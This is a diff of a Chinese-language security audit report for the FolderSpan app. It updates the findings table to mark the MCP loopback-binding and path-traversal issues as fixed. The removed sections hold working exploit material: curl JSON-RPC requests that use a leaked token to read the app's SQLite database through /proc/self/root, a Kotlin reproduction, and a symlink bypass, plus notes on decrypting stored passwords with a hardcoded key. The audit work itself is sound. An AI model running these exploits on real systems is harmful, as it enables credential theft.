@@ -8,11 +8,11 @@
 
 | OWASP API / WSTG | 状态 | 最高严重级 | 摘要 |
 |---|---|---|---|
-| API8 安全配置错误 | 存在漏洞 | 高 | MCP 绑 0.0.0.0 |
 | 密码学 | 存在漏洞 | 高 | 硬编码 AES 密钥；CBC 无 MAC |
 | API4 资源消耗 | 存在漏洞 | 中 | 设备 connect 最长等待 600s |
-| A01 访问控制 / 路径穿越 | 存在漏洞 | 高 | MCP 敏感路径仅词法匹配 |
-| MCP Origin | 设计弱化 | 中 | 无 Origin 在 Host 校验后放行；`127.` 前缀把 `127.evil.com` 当 loopback |
+| API8 安全配置错误 | 已修复 | — | MCP 默认绑 loopback；设备 API CORS 已收紧 |
+| A01 访问控制 / 路径穿越 | 已修复 | — | MCP 本地文件按真实路径再分类，并拒绝 `/proc` `/sys` `/dev` |
+| MCP Origin | 设计选择 | 低 | 无 Origin 在 Host 校验后放行（原生 MCP 客户端）；`127.evil.com` 前缀已修 |
 | API1 BOLA / SQLi / 命令注入 | 未确认 | — | 路径规范化较严；SQLDelight 参数化 |
 
 ---
@@ -76,110 +76,6 @@ SELECT password, extras FROM NetworkDrive;
 把 `password` 列交给上面的脚本即可得到 SMB/WebDAV/S3 明文口令。
 
 **修复**：删除 `DEFAULT_KEY`；每安装生成随机密钥并放入平台密钥库；网盘口令用 SQLCipher 或 Keystore wrap；改 AES-GCM；IV 用 `SecureRandom`。
-
----
-
-## 漏洞 4：MCP 对外绑定 `0.0.0.0`，缺 Origin 即放行
-
-**ID**：MCP-001  
-**严重级**：中高（有 token 则等同本机文件自动化）  
-**位置**：
-- `core/src/jvmMain/kotlin/com/folderspan/service/http/server/HttpPortSchemeSwitchingProxy.kt:21`  
-  `ServerSocket(publicHttpPort)` 未指定地址 → `0.0.0.0`
-- `core/src/jvmMain/kotlin/com/folderspan/service/mcp/http/McpHttpService.jvm.kt:35-44,98-99`
-- `core/src/commonMain/kotlin/com/folderspan/service/mcp/http/McpHttpSecurityPolicy.kt:12-19`
-- 测试：`McpSecurityAndAutomationTest.kt:61` 断言 LAN Host + `Origin=null` 通过
-
-内部 HTTP/HTTPS 听 `127.0.0.1`，对外代理听全接口。广告 URL 含全部网卡 IP。`Origin` 为空直接 `return true`。浏览器带非 loopback Origin 会被拦；**curl / Python / MCP 客户端不带 Origin**。
-
-另：`isLoopbackHost` 使用 `host.startsWith("127.")`。`127.0.0.2` 属于 `127.0.0.0/8`，本身是合法 loopback；缺陷是**字符串前缀**：`http://127.evil.com` 会被当成 loopback Origin。单独不够打 Bearer，但是 Origin 校验缺陷。
-
-### 利用代码
-
-```bash
-# MCP 开启且 token 泄漏后（对本机/实验 LAN）
-TOKEN='fmcp_<lookupId>_<secret>'
-HOST='192.168.1.20:52137'
-
-# 无 Origin，只要 Host 是广告地址
-curl -sk \
-  -H "Host: $HOST" \
-  -H "Authorization: Bearer $TOKEN" \
-  -H "Content-Type: application/json" \
-  --data '{"jsonrpc":"2.0","id":1,"method":"tools/list"}' \
-  "https://192.168.1.20:52137/mcp/stateless"
-
-# Origin 绕过演示（策略层）
-# Host=192.168.1.20 且 Origin=http://127.evil.com → isLoopbackHost("127.evil.com")==true
-```
-
-**修复**：`ServerSocket(port, backlog, InetAddress.getByName("127.0.0.1"))`；若确需 LAN，单独开关 + 强制 Origin/token。`isLoopbackHost` 只接受 `localhost` / `127.0.0.1/8` 解析后的 IP，不要字符串前缀。
-
----
-
-## 漏洞 7：MCP 敏感路径仅词法匹配，`/proc` 与中间层符号链接可读应用库
-
-**ID**：MCP-002  
-**严重级**：高（持有 MCP token 即可读 `folderspan.db` / TLS 身份；结合 CRYPTO-001 可解网盘口令）  
-**OWASP**：A01 Broken Access Control / API1  
-**位置**：
-- `core/src/commonMain/kotlin/com/folderspan/utils/SensitiveFileAccessPolicy.kt:6-9,71-101,154-157`（注释写明“不触碰文件系统”）
-- `core/src/commonMain/kotlin/com/folderspan/service/mcp/file/LocalFileEndpointGateway.kt:152-166`（只拒绝**叶子**符号链接）
-- `core/src/jvmMain/kotlin/com/folderspan/utils/FileUtils.jvm.kt:177-189,198-223`（`requireNotSymbolicLink` 只看叶子）
-- `core/src/jvmMain/kotlin/com/folderspan/utils/SensitiveFileAccessPolicy.jvm.kt:5-10`（保护 `~/.local/share/FolderSpan`）
-- 对比：设备角色 ACL 走 `PathUtils.isPathWithinRoot`，会逐段拒绝中间符号链接；MCP 本地网关**没有**走这条路径
-
-`SensitiveFileAccessPolicy.classify` 用 `normalizePathForSecurityBoundary` 做词法规范化后与保护根做前缀比较，**不** `toRealPath()`。`rejectUnsafeLocalEntry` 只检查目标 inode 是否为符号链接。因此：
-
-1. **`/proc/self/root/...`**：路径词法上不是 `~/.local/share/FolderSpan`；`/proc/self/root/.../folderspan.db` 叶子不是 symlink；Java `File` / Okio 跟随 `/proc` 视图读到真实库文件。本机探测：`/proc/self/root/home/<user>/.local/share/FolderSpan/folderspan.db` 存在且叶子 `is_symlink=false`。
-2. **中间层目录符号链接**：`/tmp/x/link/folderspan.db` 且 `link → ~/.local/share/FolderSpan` 时，叶子不是 symlink，词法路径也不匹配保护根，读文件会跟随中间链接。
-
-设备 API 的受限角色用 `isPathWithinRoot` 逐段检查，`/proc/self` 本身是 symlink，中间链接也会被拒。MCP `LocalFileEndpointGateway` 把词法策略当成唯一护栏，因此可绕过。
-
-### 利用代码（授权本地；需已开启 MCP 且持有 token）
-
-```bash
-# 词法路径不落在 ~/.local/share/FolderSpan，但读到同一 inode
-TOKEN='fmcp_<lookupId>_<secret>'
-DB='/proc/self/root'"$HOME"'/.local/share/FolderSpan/folderspan.db'
-HOST='127.0.0.1:52137'
-
-curl -sk \
-  -H "Host: $HOST" \
-  -H "Authorization: Bearer $TOKEN" \
-  -H "Content-Type: application/json" \
-  --data "$(jq -n --arg p "$DB" '{
-    jsonrpc:"2.0", id:1, method:"tools/call",
-    params:{
-      name:"folderspan_file_read",
-      arguments:{
-        locator:{ protocol:"Local", path:$p },
-        offset:0, length:4096, encoding:"base64"
-      }
-    }
-  }')" \
-  "https://$HOST/mcp/stateless"
-```
-
-```kotlin
-// 与生产网关同一入口的最小复现（不走 HTTP）
-val gateway = LocalFileEndpointGateway()
-val lexical = "/proc/self/root" +
-    System.getProperty("user.home") +
-    "/.local/share/FolderSpan/folderspan.db"
-val result = gateway.readRange(lexical, 0, 64)
-check(result.isSuccess) { "词法策略应放行 /proc 视图" }
-```
-
-```bash
-# 中间层符号链接（用户可写目录即可布置）
-ln -s "$HOME/.local/share/FolderSpan" /tmp/fs-app
-# 再把 MCP files_read 的 path 设为 /tmp/fs-app/folderspan.db
-```
-
-读出的 SQLite `NetworkDrive.password` 再用 CRYPTO-001 默认 AES 密钥离线解密。
-
-**修复**：MCP 本地读写在策略通过后对路径做 `toRealPath(NOFOLLOW)` 或逐段 `isPathWithinRoot`；对解析后的真实路径再跑一遍 `SensitiveFileAccessPolicy`。禁止 `/proc`、`/dev`、`/sys` 等伪文件系统作为 files 根。不要只检查叶子 symlink。
 
 ---
 
@@ -294,8 +190,10 @@ private const val PASSWORD = "folderspan-device-tls"
 | 项 | 说明 |
 |---|---|
 | MCP token | SHA-256 存储 + 恒定时间比较 + `SecureRandom` |
-| MCP `files` 路径 | `normalizeEndpointPath` 拒绝 `..`、`\0`、verbatim 前缀；**不**解析真实路径（见 MCP-002） |
-| 敏感路径策略 | 词法挡住直接路径；`/proc` 与中间符号链接可绕过（见 MCP-002） |
+| MCP 监听 | 默认只绑 loopback（`127.0.0.1` / `::1`）；局域网需管理页显式开关；广告 Host 与绑定一致 |
+| MCP Origin | 无 Origin 仍放行原生客户端；有 Origin 时仅 loopback；`isLoopbackHost` 只认 `localhost` / `::1` / `127.0.0.0/8` 字面 IP |
+| MCP `files` 路径 | `normalizeEndpointPath` 拒绝 `..`、`\0`、verbatim 前缀；解析真实路径后再次分类；拒绝 `/proc` `/sys` `/dev` |
+| 敏感路径策略 | 词法分类仍不碰盘；MCP 网关在 I/O 前对规范路径再跑一遍 |
 | 链接分享 CORS | 仅同 host+port（但**不比 scheme**，见下） |
 | 分享口令 | POST body；PBKDF2 恒定时间比较；按 IP 连续 5 次失败锁定 15 分钟并返回 429；客户端不再把口令放进 `pwd=` query |
 | 设备发现 TLS | JVM/Android/iOS 仍走 CIO/Darwin，从握手叶子证书算 SHA-256；并发 ping 每槽独立客户端捕获，忽略 `/ping` 自报指纹；已批准设备仍对 `TrustedDeviceCertificateStore` 校验。首次连接为 TOFU |
@@ -318,8 +216,7 @@ private const val PASSWORD = "folderspan-device-tls"
 ## 优先修复顺序
 
 1. 删除硬编码 `DEFAULT_KEY`，发现/存储改独立密钥与 AEAD。
-2. MCP 代理绑 loopback；修 `127.` 前缀；本地 files 对真实路径再跑敏感策略，拒绝 `/proc` 与中间符号链接。
-3. Android 网络安全配置与备份；桌面/iOS 会话进密钥库。
-4. 轮换并移出 `server/keystore.p12`；设备 PKCS12 口令随机化。
+2. Android 网络安全配置与备份；桌面/iOS 会话进密钥库。
+3. 轮换并移出 `server/keystore.p12`；设备 PKCS12 口令随机化。
 
-链接分享口令限速、`/static/` 路径穿越、设备发现握手钉扎，以及设备 API CORS 已修复。需要的话可按上述顺序继续提修复 PR。
+链接分享口令限速、`/static/` 路径穿越、设备发现握手钉扎、设备 API CORS、MCP loopback 绑定与本地文件真实路径校验已修复。需要的话可按上述顺序继续提修复 PR。
